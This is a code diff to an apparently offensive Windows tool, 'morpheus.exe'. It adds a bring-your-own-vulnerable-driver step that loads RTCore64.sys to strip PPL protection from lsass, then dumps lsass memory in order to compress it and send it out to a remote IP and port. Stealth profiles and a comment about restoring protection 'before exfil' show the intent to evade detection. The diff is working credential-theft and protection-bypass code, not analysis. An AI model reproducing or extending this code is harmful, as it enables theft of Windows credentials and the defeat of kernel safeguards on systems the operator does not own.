@@ -13,6 +13,9 @@
 #include <ws2tcpip.h>
 #include <time.h>
 
+#define BYOVD_IMPLEMENTATION
+#include "byovd.h"
+
 #pragma comment(lib, "ws2_32.lib")
 
 // =======================
@@ -563,29 +566,42 @@ int main(int argc, char **argv) {
     int target_port = 123;
     char keyHex[128] = {0};
 
+    char driverPath[MAX_PATH] = {0};
+    int noByovd = 0;
+
     if (argc >= 4) {
         strncpy(target_ip, argv[1], 63);
         target_port = atoi(argv[2]);
         strncpy(keyHex, argv[3], 127);
     } else {
-        printf("Usage: morpheus.exe <ip> <port> <64-hex-key> [ghost|shadow|storm]\n");
-        printf("  Profiles: ghost (stealth, slow), shadow (balanced, default), storm (fast, full dump)\n");
-        printf("  Key:      openssl rand -hex 32\n");
+        printf("Usage: morpheus.exe <ip> <port> <key> [profile] [--driver path] [--no-byovd]\n");
+        printf("  Profiles: ghost (stealth), shadow (balanced, default), storm (fast)\n");
+        printf("  --driver <path>  : path to RTCore64.sys for PPL bypass\n");
+        printf("  --no-byovd       : skip PPL bypass even if lsass is protected\n");
+        printf("  Key: openssl rand -hex 32\n");
         return 1;
     }
 
-    if (argc >= 5) {
-        int found = 0;
-        for (int i = 0; i < NUM_PROFILES; i++) {
-            if (_stricmp(argv[4], PROFILES[i].name) == 0) {
-                g_profile = &PROFILES[i];
-                found = 1;
-                break;
+    // parse optional args (position 4+)
+    for (int i = 4; i < argc; i++) {
+        if (_stricmp(argv[i], "--driver") == 0 && i + 1 < argc) {
+            strncpy(driverPath, argv[++i], MAX_PATH - 1);
+        } else if (_stricmp(argv[i], "--no-byovd") == 0) {
+            noByovd = 1;
+        } else {
+            // try as profile name
+            int found = 0;
+            for (int j = 0; j < NUM_PROFILES; j++) {
+                if (_stricmp(argv[i], PROFILES[j].name) == 0) {
+                    g_profile = &PROFILES[j];
+                    found = 1;
+                    break;
+                }
             }
-        }
-        if (!found) {
-            printf("[!] Unknown profile '%s'. Use ghost, shadow, or storm.\n", argv[4]);
-            return 1;
+            if (!found) {
+                printf("[!] Unknown argument '%s'.\n", argv[i]);
+                return 1;
+            }
         }
     }
     printf("[*] Profile: %s (delay %d-%dms, dump type %d)\n",
@@ -606,12 +622,46 @@ int main(int argc, char **argv) {
     if (!pid) { printf("[!] Target not found.\n"); return 1; }
     printf("[+] PID %lu\n", pid);
 
+    // --- BYOVD: PPL bypass if needed ---
+    BYOVD_CTX byovd = {0};
+    int byovdActive = 0;
+
+    if (!noByovd && IsLsassPPL(pid)) {
+        printf("[*] lsass is PPL protected.\n");
+        if (driverPath[0]) {
+            wchar_t wDriverPath[MAX_PATH];
+            MultiByteToWideChar(CP_ACP, 0, driverPath, -1, wDriverPath, MAX_PATH);
+            if (ByovdInit(&byovd, pid, wDriverPath)) {
+                if (ByovdDisablePPL(&byovd)) {
+                    byovdActive = 1;
+                }
+            }
+            if (!byovdActive) {
+                printf("[!] BYOVD failed. Use --no-byovd to skip, or fix driver path.\n");
+                ByovdRestoreAndCleanup(&byovd);
+                return 1;
+            }
+        } else {
+            printf("[!] lsass is PPL but no --driver specified. Use --driver <RTCore64.sys>\n");
+            printf("    Or --no-byovd to attempt dump anyway (will likely fail).\n");
+            if (!noByovd) return 1;
+        }
+    }
+
     // --- dump ---
     char *dumpBuf = NULL; size_t dumpSz = 0;
     if (!DumpProcessToMemory(pid, &dumpBuf, &dumpSz)) {
-        printf("[!] Dump failed.\n"); return 1;
+        printf("[!] Dump failed.\n");
+        if (byovdActive) ByovdRestoreAndCleanup(&byovd);
+        return 1;
     }
     printf("[+] Dumped %zu bytes.\n", dumpSz);
+
+    // --- restore PPL ASAP (before exfil) ---
+    if (byovdActive) {
+        ByovdRestoreAndCleanup(&byovd);
+        byovdActive = 0;
+    }
 
     // --- compress ---
     char *compBuf = NULL; size_t compSz = 0;
